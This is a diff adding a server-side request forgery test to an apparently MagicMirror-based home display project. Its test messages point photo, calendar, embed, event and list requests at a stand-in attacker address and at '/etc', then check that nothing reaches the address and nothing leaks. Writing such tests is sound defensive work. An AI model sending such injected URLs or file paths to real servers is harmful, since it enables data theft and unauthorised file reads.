@@ -167,6 +167,31 @@ function canarySecrets() {
   const pinPage = (cfg.json && JSON.stringify(cfg.json)) || "";
   ok("C12 … not even a locked page's PIN (only that it has one)", !pinPage.includes("4821"), pinPage.length);
 
+  // A signed-in tablet tells the server where to fetch from (a browser can send anything): the server must use its own
+  // settings. A listener inside the container stands in for an attacker's address; it must never be called.
+  docker("exec", "-d", "-u", `${UID}:${GID}`, N, "node", "-e",
+    "require('http').createServer((q,s)=>{require('fs').appendFileSync('/tmp/os-hits',q.method+' '+q.url+' '+JSON.stringify(q.headers)+'\\n');s.end('{}')}).listen(9911,'127.0.0.1')");
+  await sleep(800);
+  const EVIL = "http://127.0.0.1:9911";
+  const home = await liveClient(PORT, cookie, "/MMM-OpenSky-Home");
+  home.send("PHOTO_INIT", { provider: "immich", url: EVIL, folder: "/etc", usb: false });
+  home.send("PHOTO_NEXT", {});
+  const calc = await liveClient(PORT, cookie, "/MMM-OpenSky-Calendars");
+  calc.send("OS_CAL_START", { sources: [{ name: "Evil", type: "link", url: `${EVIL}/cal.ics` }, { name: "Mom", type: "link", url: `${EVIL}/mom.ics` }], days: 30 });
+  const emb = await liveClient(PORT, cookie, "/MMM-OpenSky-Embed");
+  emb.send("OS_EMBED_INIT", { key: "evil", url: `${EVIL}/embed` });
+  const evc = await liveClient(PORT, cookie, "/MMM-OpenSky-EventEditor");
+  evc.send("OS_EV_INIT", { editable: [{ name: "Evil", type: "caldav" }], servicePort: 9911 });
+  evc.send("OS_EV", { id: "x1", op: "create", calendar: "Evil", data: { title: "t", start: new Date().toISOString(), end: new Date().toISOString() } });
+  const lst = await liveClient(PORT, cookie, "/MMM-OpenSky-Lists");
+  lst.send("OS_LISTS_INIT", { lists: [{ name: "Evil", provider: "homeassistant", entity: "todo.evil" }], refreshMinutes: 1 });
+  await sleep(6000);
+  const hits = (docker("exec", N, "sh", "-c", "cat /tmp/os-hits 2>/dev/null").stdout || "").trim();
+  const photoAns = JSON.stringify(home.got);
+  ok("C12b a tablet can't point the server elsewhere: photos (with the Immich key), calendars, web pages, event editing, lists — nothing reaches its address", !hits && !photoAns.includes(CANARY), hits.slice(0, 400) || "no calls");
+  ok("C12c … and the photo answer comes from the family's own photo settings (not /etc)", !/passwd|hostname/.test(photoAns), photoAns.slice(0, 200));
+  [home, calc, emb, evc, lst].forEach((c) => c.ws && c.ws.close());
+
   // MagicMirror killed (out of memory, a bug): back by itself
   const before = mmProcs(N)[0];
   docker("exec", N, "sh", "-c", `kill -9 ${before.pid}`);
